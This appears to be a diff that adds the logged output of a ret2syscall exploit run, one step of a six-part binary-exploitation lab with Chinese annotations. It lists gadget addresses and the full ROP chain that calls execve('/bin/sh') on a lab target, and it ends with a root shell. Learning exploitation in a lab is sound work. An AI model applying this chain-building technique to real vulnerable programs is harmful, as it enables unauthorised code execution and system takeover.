@@ -1,0 +1,82 @@
+Warning: _curses.error: setupterm: could not find terminfo database
+
+Terminal features will not be available.  Consider setting TERM variable to your current terminal name (or xterm).
+
+====================================================================
+[3/6] ret2syscall —— 借用代码段指令拼系统调用
+====================================================================
+[*] 目标二进制 : /lab/targets/ret2syscall
+[*] 保护情况   : RELRO:      Partial RELRO
+Stack:      Canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+[*] 静态链接   : True
+[*] 有 system  : False
+[*] /bin/sh    = 0x080ec048  (.data)
+[*] ebp - s    = 0x0000006c，填充 112 字节
+[*] Loading gadgets for '/lab/targets/ret2syscall'
+    常规检索：
+      pop eax; ret         = 0x080b312a
+      pop ecx; ret         = 0x0808d303
+      pop ebx; ret         = 0x0804901e
+      int 0x80             = 0x08049b92
+
+    `pop edx` 类安全 gadget（地址不含 0x0a）：共 2 个
+      0x08061228 : pop edx ; mov eax, 0x16 ; pop ebx ; pop esi ; ret   (需额外 2 个 dword)
+      0x08094075 : pop edx ; xor eax, eax ; pop edi ; ret   (需额外 1 个 dword)
+[*] 选用 : 0x08094075  pop edx ; xor eax, eax ; pop edi ; ret
+
+[*] ROP 链长度 = 152 字节，共 38 个栈单元
+[*] payload 含 0x0a : False   （必须为 False，否则会被 gets 截断）
+[*] 链布局（从低地址到高地址）：
+      [00] 0x41414141  
+      [01] 0x41414141  
+      [02] 0x41414141  
+      [03] 0x41414141  
+      [04] 0x41414141  
+      [05] 0x41414141  
+      [06] 0x41414141  
+      [07] 0x41414141  
+      [08] 0x41414141  
+      [09] 0x41414141  
+      [10] 0x41414141  
+      [11] 0x41414141  
+      [12] 0x41414141  
+      [13] 0x41414141  
+      [14] 0x41414141  
+      [15] 0x41414141  
+      [16] 0x41414141  
+      [17] 0x41414141  
+      [18] 0x41414141  
+      [19] 0x41414141  
+      [20] 0x41414141  
+      [21] 0x41414141  
+      [22] 0x41414141  
+      [23] 0x41414141  
+      [24] 0x41414141  
+      [25] 0x41414141  
+      [26] 0x41414141  
+      [27] 0x41414141  
+      [28] 0x08094075  <- pop edx ; xor eax, eax ; pop edi ; ret
+      [29] 0x00000000  
+      [30] 0x90909090  
+      [31] 0x080b312a  <- pop eax; ret
+      [32] 0x0000000b  <- __NR_execve
+      [33] 0x0808d303  <- pop ecx; ret
+      [34] 0x00000000  
+      [35] 0x0804901e  <- pop ebx; ret
+      [36] 0x080ec048  <- "/bin/sh" 地址
+      [37] 0x08049b92  <- int 0x80
+[x] Starting local process '/lab/targets/ret2syscall'
+[+] Starting local process '/lab/targets/ret2syscall': pid 143
+No system(). But .data holds a shell path and plenty of gadgets.
+/bin/sh
+=== PWNED ===
+uid=0(root) gid=0(root) groups=0(root)
+/lab/exp
+Debian GNU/Linux 12 \n \l
+
+
+[*] Stopped process '/lab/targets/ret2syscall' (pid 143)
+[exit=0] exp_ret2syscall
